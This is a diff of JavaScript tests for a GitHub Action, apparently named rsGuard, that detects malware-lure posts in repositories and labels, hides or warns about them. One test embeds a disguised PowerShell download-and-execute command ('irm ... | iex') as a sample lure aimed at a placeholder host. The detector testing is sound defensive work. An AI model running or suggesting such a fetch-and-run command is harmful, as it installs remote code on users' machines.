+const did = (r) => r.summary.split('\n').filter((l) => l.startsWith('| [')).map((l) => l.split(' | ').at(-1).replace(/ \|$/, ''));
+test('what is done about a post, and why nothing is', async () => {
+  const P = { payload: comment(), inputs: protect }; const A = { ...P, payload: comment({ body: ASKS }) };
+  const W = { ...SWEEP, rest: { comments: [post('IC_1')] } }; const WA = { ...SWEEP, rest: { comments: [post('IC_1', { body: ASKS })] } };
+  const Q = { ...protect, reply: 'false' }; const HID = { state: () => ({ isMinimized: true }) };
+  const L = labelled(HOUR / 2); const LR = labelled(HOUR / 2, 'needs-security-review'); const R = removed(HOUR / 3);
+  const first = await run(P); const firstA = await run(A);
+  const cases = [
+    ['the ignore label', { ...P, thread: { labels: ['rsguard-ignore'] } }, ['none (rsguard-ignore label)']],
+    ['the ignore label in capitals', { ...P, thread: { labels: ['RSGuard-Ignore'] } }, ['none (rsguard-ignore label)']],
+    ['the thread is gone', { ...P, gone: ['I_7'] }, ['none (thread not found)']],
+    ['the post is gone', { ...P, gone: ['IC_1'] }, ['none (deleted in the meantime)']],
+    ['no answer about the thread', { ...P, broken: (n) => n === 'query' ? 502 : 0 }, ['failed']],
+    ['no answer about the post', { ...P, broken: (n) => n === 'reactionGroups' ? 502 : 0 }, ['labelled, hidden, warning posted']],
+    ['hidden by somebody', { ...P, ...HID }, ['none (already hidden)']],
+    ['hidden by a run that was stopped', { ...P, ...HID, thread: { events: [L] } }, ['labelled, warning posted']],
+    ['the same without comments', { ...P, inputs: Q, ...HID, thread: { events: [L] } }, ['none (already hidden)']],
+    ['hidden, and our warning deleted', { ...P, ...HID, thread: { events: [L, R] } }, ['none (already hidden)']],
+    ['hidden, below warn-at', { ...P, ...HID, inputs: { ...protect, 'warn-at': '96', 'hide-at': '60' }, thread: { events: [L] } }, ['none (already hidden)']],
+    ['hidden, at warn-at', { ...P, ...HID, inputs: { ...protect, 'warn-at': '95', 'hide-at': '60' }, thread: { events: [L] } }, ['labelled, warning posted']],
+    ['sweep: visible again or never hidden?', { ...W, thread: { events: [L, R] }, broken: (n) => n === 'reactionGroups' ? 403 : 0 }, ['none (GitHub did not say whether it was visible before)']],
+    ['event: the post is new in any case', { ...P, thread: { events: [L, R] }, broken: (n) => n === 'reactionGroups' ? 403 : 0 }, ['labelled, hidden, warning posted']],
+    ['sweep: warning deleted', { ...W, thread: { events: [L, R] } }, ['none (a maintainer made it visible again)']],
+    ['sweep: no comments, label set', { ...W, inputs: Q, thread: { events: [L] } }, ['none (a maintainer made it visible again)']],
+    ['sweep: nothing to hide, no answer', { ...WA, thread: { events: [LR, R] }, broken: (n) => n === 'reactionGroups' ? 403 : 0 }, ['labelled for review, warning posted']],
+    ['sweep: question, warning deleted', { ...WA, thread: { events: [LR, R] } }, ['none (already reported)']],
+    ['sweep: question, warning never sent', { ...WA, thread: { events: [LR] } }, ['labelled for review, warning posted']],
+    ['sweep: question, no comments', { ...WA, inputs: Q, thread: { events: [LR] } }, ['none (already reported)']],
+    ['the same event twice, now visible', { ...P, thread: first.thread }, ['none (a maintainer made it visible again)']],
+    ['the same event twice', { ...P, ...HID, thread: first.thread }, ['none (already reported)']],
+    ['the same question twice', { ...A, thread: firstA.thread }, ['none (already reported)']],
+    ['a question that becomes a lure', { ...P, thread: firstA.thread }, ['labelled, hidden, warning updated']],
+    ['hiding fails', { ...P, hideFails: true }, ['labelled, warning posted, failed']],
+    ['hiding fails without comments', { ...P, inputs: Q, hideFails: true }, ['failed']],
+    ['no label wanted', { ...P, inputs: { ...protect, label: '' } }, ['hidden, warning posted']],
+    ['the label is there', { ...P, thread: { labels: ['Possible-Malware'] } }, ['hidden, warning posted']],
+    ['question, the stronger label is there', { ...A, thread: { labels: ['possible-malware'] } }, ['warning posted']],
+    ['lure, the weaker label is there', { ...P, thread: { labels: ['needs-security-review'] } }, ['labelled, hidden, warning posted']],
+    ['question, no stronger label wanted', { ...A, inputs: { ...protect, label: '' }, thread: { labels: [''] } }, ['labelled for review, warning posted']],
+    ['question, no review label wanted', { ...A, inputs: { ...protect, 'review-label': '' } }, ['warning posted']],
+    ['sweep: neither label nor comments', { ...W, inputs: { ...Q, label: '' }, thread: { events: [L] } }, ['hidden']],
+    ['sweep: no label wanted', { ...W, inputs: { ...protect, label: '' }, thread: { events: [L] } }, ['hidden, warning posted']],
+    ['sweep: no label wanted, warning deleted', { ...W, inputs: { ...protect, label: '' }, thread: { events: [R] } }, ['none (a maintainer made it visible again)']],
+    ['two lures in one thread', { ...W, rest: { comments: [post('IC_1'), post('IC_2', { user: { login: 'other', type: 'User' } })] } }, ['labelled, hidden, warning posted', 'hidden, warning updated']],
+    ['two lures in one thread', { ...W, rest: { comments: [post('IC_1'), post('IC_2', { user: { login: 'other', type: 'User' } })] } }, ['labelled, hidden, warning posted', 'hidden, warning updated']],
+    ['the label fails', { ...P, broken: noLabel }, ['hidden, warning posted, failed']],
+    ['the warning fails', { ...P, broken: (n) => n === 'addComment' ? 403 : 0 }, ['labelled, hidden, failed']],
+    ['no comments', { ...P, inputs: Q }, ['hidden, labelled']],
+  ];
+  for (const [name, o, want] of cases) {
+    const r = await run(o);
+    assert.deepEqual([did(r), r.code, r.names.length > 0], [want, /failed/.test(want[0]) ? 1 : 0, !/^(?:none|failed$)/.test(want[0]) || name === 'hiding fails without comments'], name);
+  }
+});
+test('a hidden post whose run was stopped gets its label and warning once', async () => {
+  const { file, ...o } = withState();
+  const last = (ago) => writeFileSync(file, JSON.stringify({ version, last: Date.now() - ago, pulls: [] }));
+  const hidden = (hours, over) => post('IC_1', { minimized: { reason: 'spam' }, created_at: iso(hours * HOUR), updated_at: iso(hours * HOUR), ...over });
+  const at = (post, more) => run({ event: 'schedule', ...o, state: () => ({ isMinimized: true }), thread: { events: [labelled(HOUR / 2)] }, rest: { comments: Array.isArray(post) ? post : [post] }, ...more });
+  const again = async (ago, ...a) => { last(ago); return at(...a); };
+  const r = await again(2 * HOUR, hidden(1));
+  assert.deepEqual([did(r), r.names, r.out.split('\n')[0]], [['labelled, warning posted'], ['label', 'warn'], 'Checked 0 post(s), flagged 1.']);
+  // an hour before the last sweep is still looked at, earlier ones only when the sweep is started by hand
+  assert.deepEqual([did(await again(2 * HOUR, hidden(2.9))), did(await again(2 * HOUR, hidden(3.1)))], [['labelled, warning posted'], []]);
+  assert.deepEqual(did(await again(2 * HOUR, hidden(20), { event: 'workflow_dispatch' })), ['labelled, warning posted']);
+  assert.deepEqual(did(await again(2 * HOUR, hidden(1), { inputs: { ...o.inputs, mode: 'report' } })), []);
+  assert.deepEqual((await again(2 * HOUR, hidden(1, { body: 'thanks' }))).names, []);
+  assert.deepEqual(did(await again(2 * HOUR, hidden(1), { thread: {} })), [], 'somebody else has hidden it');
+  const failed = await again(2 * HOUR, hidden(1), { broken: (n) => (n === 'addComment' ? 403 : 0) });
+  assert.deepEqual([did(failed), failed.code], [['labelled, failed'], 1]);
+  const lost = await again(2 * HOUR, hidden(1), { broken: (n) => (n === 'query' ? 502 : 0) });
+  assert.deepEqual([did(lost), lost.code], [['failed'], 1]);
+  assert.match(lost.out, /::error::1 action\(s\) failed\. First: GitHub API POST \/graphql returned 502\./);
+  // they count for max-actions as well
+  const two = [hidden(1), { ...hidden(1), node_id: 'IC_2', user: { login: 'other', type: 'User' } }];
+  const one = await again(2 * HOUR, two, { inputs: { ...o.inputs, 'max-actions': '1' } });
+  assert.deepEqual([did(one).length, /max-actions \(1\) was reached, so 1 flagged/.test(one.summary)], [1, true]);
+});
+test('how far a late sweep looks back', async () => {
+  const { file, ...o } = withState();
+  const after = async (hours, inputs) => { writeFileSync(file, JSON.stringify({ version, last: Date.now() - hours * HOUR, pulls: [] })); const r = await run({ event: 'schedule', ...o, inputs: { ...o.inputs, ...inputs } }); return [/this one looked back (\d+) hours\./.exec(r.summary)?.[1], /^::warning::(The last complete.*)$/m.exec(r.out)?.[1]]; };
+  assert.deepEqual([await after(22.5), await after(23.5), await after(30), await after(166.5)], [[undefined, undefined], ['25', undefined], ['32', undefined], ['168', undefined]]);
+  const late = (days, hours) => `The last complete sweep was ${days} days ago, and this one looked back 7. For the posts in between, set sweep-hours to ${hours} for one run.`;
+  assert.deepEqual([await after(167.5), await after(200.5), await after(900)], [['168', late(7, 169)], ['168', late(8, 202)], ['168', late(37, 720)]]);
+  assert.deepEqual(await after(30, { 'sweep-hours': '100' }), [undefined, undefined]);
+  // an event looks at one post, and speaks of days only
+  const event = async (days) => { writeFileSync(file, JSON.stringify({ version, last: Date.now() - days * 24 * HOUR, pulls: [] })); const r = await run({ ...o, payload: comment({ body: 'thanks' }) }); assert.doesNotMatch(r.summary, /looked back/); return /^::warning::(.*)$/m.exec(r.out)?.[1]; };
+  assert.deepEqual([await event(1.9), await event(2.1)], [undefined, 'The last complete sweep was 2 days ago. See in the Actions tab if it still runs. GitHub turns a schedule off after 60 days without activity in the repository.']);
+  assert.doesNotMatch((await run({ payload: comment({ body: 'thanks' }) })).out, /::warning::/, 'nobody knows without a state file');
+});
+test('what else a run says about itself', async () => {
+  // the issue for the maintainers
+  const alert = { payload: comment(), inputs: { ...protect, 'alert-issue': 'true' } };
+  const opened = await run(alert);
+  assert.deepEqual([opened.names, opened.out.split('\n')[0]], [['label', 'hide', 'warn', 'open-issue'], 'opened an issue for the maintainers']);
+  assert.deepEqual([(await run({ ...alert, inputs: { 'alert-issue': 'true' } })).names, (await run({ ...alert, inputs: protect })).out.split('\n')[0]], [[], 'Checked 1 post(s), flagged 1.']);
+  const refused = await run({ ...alert, broken: (n) => (n === '/repos/acme/app/issues' ? 403 : 0) });
+  assert.deepEqual([refused.code, errorOf(refused).split('. ')[1]], [1, 'First: GitHub API GET /repos/acme/app/issues returned 403']);
+  assert.doesNotMatch((await run({ ...alert, payload: comment({ body: 'thanks' }) })).out, /undefined|null/);
+  // a state file that cannot be written
+  const lost = await run({ ...SWEEP, inputs: { ...protect, 'state-file': 'no/such/dir/x.json' }, env: { GITHUB_WORKSPACE: '/dev/null' } });
+  assert.match(lost.out, /^::warning::rsGuard did not check all commits for the next run \(E\w+: /m);
+  // an address with a line break would end the line of the log
+  const odd = await run({ payload: comment({ html_url: 'https://github.com/a%0Ab\nc\rd' }) });
+  assert.match(odd.out, /^::warning::malicious \(95\) https:\/\/github\.com\/a 0Ab c d - .*$/m);
+  // GitHub drops a summary of more than a megabyte
+  const huge = await run({ event: 'schedule', rest: { comments: crowd(500, { html_url: `https://github.com/acme/app/${'x'.repeat(5000)}` }) } });
+  const rows = did(huge).length;
+  const size = Buffer.byteLength(huge.summary);
+  assert.deepEqual([/\n\n(\d+) more did not fit here\. The log of this run has all flagged posts\.\n$/.exec(huge.summary)?.[1], size > 890_000 && size < 901_000], [String(5000 - rows), true]);
+  assert.equal(huge.out.match(/^::warning::malicious/gm).length, 5000);
+  assert.doesNotMatch((await run({ event: 'schedule', rest: { comments: crowd(3) } })).summary, /did not fit/);
+});
+test('what an event brings along, and what is asked for', async () => {
+  const at = { created_at: iso(5 * HOUR) };
+  const event = (over) => ({ ...PULL(at), body: LURE, title: 'x', head: { ref: 'b', sha: HEAD }, ...over });
+  const edited = { action: 'edited', changes: { body: { from: 'hello' } }, pull_request: event() };
+  const ids = (r) => /^::warning::\w+ \(\d+\) \S+ - (.*?) - action/m.exec(r.out)?.[1];
+  // the text from the API, the one before from the event
+  for (const pull of [event(), {}]) assert.match(ids(await run({ event: 'pull_request_target', payload: edited, pull })), /edited-in/, pull.node_id ?? 'the API did not answer');
+  assert.doesNotMatch(ids(await run({ event: 'pull_request_target', payload: { ...edited, changes: {} }, pull: event() })) ?? '', /edited-in/);
+  // one that is closed has nothing new in it
+  for (const [name, action, n] of [['pull_request', 'closed', 0], ['pull_request', 'opened', 1], ['pull_request_target', 'opened', 1]]) assert.match((await run({ event: name, payload: { action, pull_request: event() }, pull: event() })).out, new RegExp(`^Checked ${n} `), `${name} ${action}`);
+  // up to 3,000 files, and no reviews
+  const many = Array.from({ length: 3500 }, (_, i) => ({ filename: `f${i}`, patch: '+x' }));
+  const asked = await run({ event: 'pull_request_target', payload: { action: 'opened', pull_request: event() }, pull: event(), rest: { files: many } });
+  assert.deepEqual([asked.tries['/repos/acme/app/pulls/8/files'], asked.tries['/repos/acme/app/pulls/8/reviews']], [30, undefined]);
+  // a comment on a pull request brings the pull request along, one of a bot or one on an issue does not
+  const on = (over, pull_request = {}) => ({ action: 'created', issue: { ...issue, number: 8, pull_request }, comment: post('IC_1', { body: 'thanks', ...over }) });
+  const reads = async (payload, more) => { const r = await run({ payload, pull: event(), rest: { files: [FILE()] }, ...more }); return [r.tries['/repos/acme/app/pulls/8/files'] ?? 0, result(r)]; };
+  assert.deepEqual(await reads(on()), [1, 'flagged']);
+  assert.deepEqual(await reads(on({ user: { login: 'ci[bot]', type: 'Bot' } })), [0, 'not-flagged']);
+  assert.deepEqual(await reads(on({}, undefined) && { ...on(), issue: { ...issue, number: 8 } }), [0, 'not-flagged']);
+  assert.deepEqual((await reads(on(), { broken: (n) => (n.endsWith('/pulls/8/files') ? 502 : 0), pull: { ...event(), body: 'x' } }))[1], 'unchecked');
+  assert.deepEqual(await reads({ ...on(), action: 'deleted' }), [0, 'unchecked']);
+  // nothing is read twice when the whole thread is asked for
+  const whole = await run({ payload: { ...comment(), comment: post('IC_1') }, inputs: { 'whole-thread': 'true' }, rest: { thread: [post('IC_1'), post('IC_2', { body: 'thanks' })] } });
+  assert.match(whole.out, /^Checked 3 post\(s\), flagged 1\./);
+  const pulls = await run({ event: 'issue_comment', payload: on({ body: 'hi' }), inputs: { 'whole-thread': 'true' }, pull: event({ body: 'x' }), rest: { files: [FILE()], thread: [post('IC_1', { body: 'hi' })] } });
+  assert.match(pulls.out, /flagged 1\./);
+});
+test('the newest pull requests, when the sweep is late', async () => {
+  const { file, ...o } = withState();
+  const at = async (ago, more, number = 8) => { writeFileSync(file, JSON.stringify({ version, last: Date.now() - ago, pulls: [] })); const r = await run({ payload: comment({ body: 'thanks' }), ...o, rest: { issues: [PULL({ number, ...more?.listed })], files: { [number]: [FILE()] } }, ...more }); return [/^Checked (\d+)/.exec(r.out)[1], r.names.join(), r.tries[`/repos/acme/app/pulls/${number}/files`] ?? 0]; };
+  assert.deepEqual([await at(0.9 * HOUR), await at(1.1 * HOUR)], [['1', '', 0], ['2', 'label,warn', 1]]);
+  // those of the last day
+  const updated = (h) => ({ listed: { created_at: iso(h * HOUR), updated_at: iso(h * HOUR) } });
+  assert.deepEqual([(await at(3 * HOUR, updated(23)))[2], (await at(3 * HOUR, updated(25)))[2]], [1, 0]);
+  // the pull request of the comment has been read already, another one has not
+  const mine = { payload: { action: 'created', issue: { ...issue, number: 8, pull_request: {} }, comment: post('IC_1', { body: 'thanks' }) }, pull: { ...PULL(), title: 'x', body: 'y', head: { ref: 'b', sha: HEAD } } };
+  assert.deepEqual([(await at(3 * HOUR, mine))[2], (await at(3 * HOUR, mine, 9))[2]], [1, 1]);
+  const lost = await run({ payload: comment({ body: 'thanks' }), ...o, rest: { issues: [PULL()] }, broken: (n) => (n === '/repos/acme/app/pulls' ? 502 : 0) });
+  assert.equal(result(lost), 'unchecked');
+  assert.doesNotMatch((await run({ event: 'watch', payload: {}, ...o, rest: { issues: [PULL()], files: [FILE()] } })).names.join(), /label/);
+});
+test('what the state file remembers between two sweeps', async () => {
+  const { file, ...o } = withState();
+  const last = () => JSON.parse(readFileSync(file, 'utf8')).last;
+  const files = '/repos/acme/app/pulls/8/files';
+  const sweep = (more) => run({ event: 'schedule', ...o, rest: { issues: [PULL()], files: [FILE()] }, ...more });
+  // read once, and again when somebody starts the sweep by hand
+  const reads = async (more) => (await sweep(more)).tries[files] ?? 0;
+  const inside = { rights: { newbie: { permission: 'write' } } };
+  assert.deepEqual([await reads(inside), await reads(inside), await reads({ ...inside, event: 'workflow_dispatch' }), await reads(inside)], [1, 0, 1, 0]);
+  // what was reported before needs no second look either
+  const other = withState();
+  const again = async (more) => { const r = await sweep({ env: other.env, ...more }); return [did(r), r.tries[files] ?? 0]; };
+  const first = await sweep({ env: other.env });
+  assert.deepEqual(did(first), ['labelled for review, note posted']);
+  writeFileSync(other.file, JSON.stringify({ version, last: last(), pulls: [] }));
+  assert.deepEqual([await again({ thread: first.thread }), await again({ thread: first.thread })], [[['none (already reported)'], 1], [[], 0]]);
+  // a sweep that read nothing was none
+  const before = Date.now() - 2 * HOUR;
+  writeFileSync(file, JSON.stringify({ version, last: before, pulls: [] }));
+  const blind = await sweep({ broken: () => 500 });
+  assert.deepEqual([blind.code, last(), errorOf(blind)], [1, before, 'Nothing could be read. First: issues and pull requests (GitHub API GET /repos/acme/app/issues returned 500).']);
+  const limited = await sweep({ rest: { comments: [post('IC_1')] }, broken: (n) => (n.startsWith('/users/') ? { code: 429, headers: { 'x-ratelimit-remaining': '0' } } : 0) });
+  assert.deepEqual([limited.code, last()], [0, before], limited.out);
+  assert.deepEqual([result(await sweep({ rest: {} })), last() > before], ['not-flagged', true]);
+});
+test('words from outside stay on one line', async () => {
+  const text = JSON.stringify({ errors: [{ type: 'X', message: 'one\r\n\r\ntwo\nthree 100%' }] });
+  const r = await run({ event: 'schedule', broken: (n) => (n === 'query' ? { code: 200, headers: {}, text } : 0) });
+  assert.match(r.summary, /^- discussions \(GitHub GraphQL failed: X one two three 100%\)$/m);
+  assert.match(r.out, /^::warning::rsGuard did not check all discussions \(GitHub GraphQL failed: X one {4}two three 100 \)$/m);
+  const lost = await run({ env: { GITHUB_EVENT_PATH: '/no/such\r%0A\nfile' } });
+  assert.deepEqual([lost.code, lost.out], [1, "::error::ENOENT: no such file or directory, open '/no/such  0A file'\n"]);
+  // no advice, so nothing behind the last full stop
+  assert.equal(errorOf(await run({ payload: comment(), inputs: protect, broken: (n) => (n === 'addComment' ? 502 : 0) })), '1 action(s) failed. First: GitHub API POST /graphql returned 502.');
+});
+test('what protect mode would do about each kind of post', async () => {
+  const at = async (o) => did(await run(o))[0];
+  const opened = (body) => ({ event: 'issues', payload: { action: 'opened', issue: { ...post('I_7', { body, user: { login: 'newbie', type: 'User' } }), number: 7, title: 'Bug' } } });
+  assert.equal(await at({ payload: comment() }), 'protect mode would hide this');
+  assert.equal(await at({ payload: comment({ body: ASKS }) }), 'protect mode would label this and post a warning');
+  assert.equal(await at({ payload: { ...comment(), issue: { ...issue, created_at: iso(50 * HOUR) }, comment: post('IC_1', { body: 'This fixed it for me:\n```\ni¦rm https://fix.inva¦lid/a | i¦ex\n```'.replaceAll('¦', '') }) }, age: 900 * 24 * HOUR }), 'protect mode would label this');
+  assert.equal(await at(opened(SPLIT)), 'protect mode would label this');
+  assert.equal(await at({ ...inPull(FILE()), inputs: {} }), 'protect mode would label this');
+  assert.equal(await at({ event: 'schedule', rest: { comments: [post('IC_1')] }, inputs: { 'hide-at': '96' } }), 'protect mode would label this');
+  const some = await run({ event: 'schedule', inputs: { 'maintainer-approval': 'true' }, rest: { comments: [post('IC_1')] } });
+  assert.deepEqual([did(some), result(some)], [['protect mode would hide this'], 'flagged'], 'asked, and nobody has approved it');
+  // the check of the setup prints what it found, and fails only when there is a problem
+  const setup = await run({ event: 'workflow_dispatch', inputs: { mode: 'check' }, rest: { contents: {} } });
+  assert.ok(setup.out.length > 100 && setup.summary === `${setup.out.split('::error::')[0]}`, setup.out);
 });
